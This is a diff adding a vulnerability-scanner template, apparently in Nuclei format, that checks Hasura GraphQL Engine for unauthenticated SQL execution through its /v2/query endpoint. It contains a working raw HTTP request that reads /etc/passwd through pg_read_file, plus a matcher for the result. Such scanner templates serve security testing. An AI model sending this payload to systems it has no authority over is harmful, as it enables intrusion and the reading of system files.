@@ -1,0 +1,28 @@
+id: hasura-graphql-psql-exec
+name: Hasura GraphQL Engine - Remote Code Execution
+author: Udyz
+severity: critical
+description: Hasura GraphQL Engine allows remote unauthenticated users to execute arbitrary SQL statements via the '/v2/query' endpoint (aka remote code execution).
+tags:
+- graphql
+- edb
+- hasura
+- rce
+- vuln
+- nuclei
+references:
+- https://www.exploit-db.com/exploits/49802
+info:
+  cwe-id: CWE-77
+  cvss-score: 10
+  cvss-metrics: CVSS:3.0/AV:N/AC:L/PR:N/UI:N/S:C/C:H/I:H/A:H
+  imported-from: nuclei
+requests:
+- raw:
+  - "POST /v2/query HTTP/1.1\nHost: {{Host}}\nContent-Type: application/json\n\n{\n  \"type\": \"bulk\",\n  \"source\": \"default\",\n  \"args\":[\n    {\n      \"type\": \"run_sql\",\n      \"args\": {\n        \"source\":\"default\",\n        \"sql\":\"SELECT pg_read_file('/etc/passwd',0,100000);\",\n        \"cascade\": false,\n        \"read_only\": false\n      }\n    }\n  ]\n}"
+  redirects: false
+  matchers-condition: or
+  matchers:
+  - type: regex
+    regex:
+    - (?-ms:root:.*:0:0:)
